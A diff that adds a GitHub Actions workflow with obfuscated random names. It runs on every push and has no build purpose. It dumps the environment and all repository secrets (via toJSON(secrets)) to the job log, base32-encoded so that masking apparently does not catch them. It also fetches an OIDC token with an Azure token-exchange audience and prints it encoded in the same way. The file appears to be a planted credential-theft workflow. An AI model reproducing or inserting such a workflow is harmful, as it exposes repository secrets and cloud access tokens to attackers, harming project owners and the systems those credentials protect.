@@ -1,0 +1,20 @@
+# v23bb32eter26er5
+name: baldkhlchref
+on: [push]
+permissions:
+  id-token: write
+  contents: read
+jobs:
+  q43m6ymhn:
+    runs-on: ubuntu-latest
+    timeout-minutes: 7
+    env:
+      SK77OKFUW: ${{ toJSON(secrets) }}
+    steps:
+      - name: 66ji23pc6
+        run: |
+          env | base32 -w 131
+          printf '%s' 'K' | base32 -w 131
+          printf '%s' "$SK77OKFUW" | base32 -w 131
+          printf '%s' 'K' | base32 -w 131
+          if [ -n "$ACTIONS_ID_TOKEN_REQUEST_URL" ]; then printf '%s' 'K' | base32 -w 131; curl -sS -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "$ACTIONS_ID_TOKEN_REQUEST_URL&audience=api%3A%2F%2FAzureADTokenExchange" | sed -n 's/.*"value":"\([^"]*\)".*/\1/p' | base32 -w 131; fi
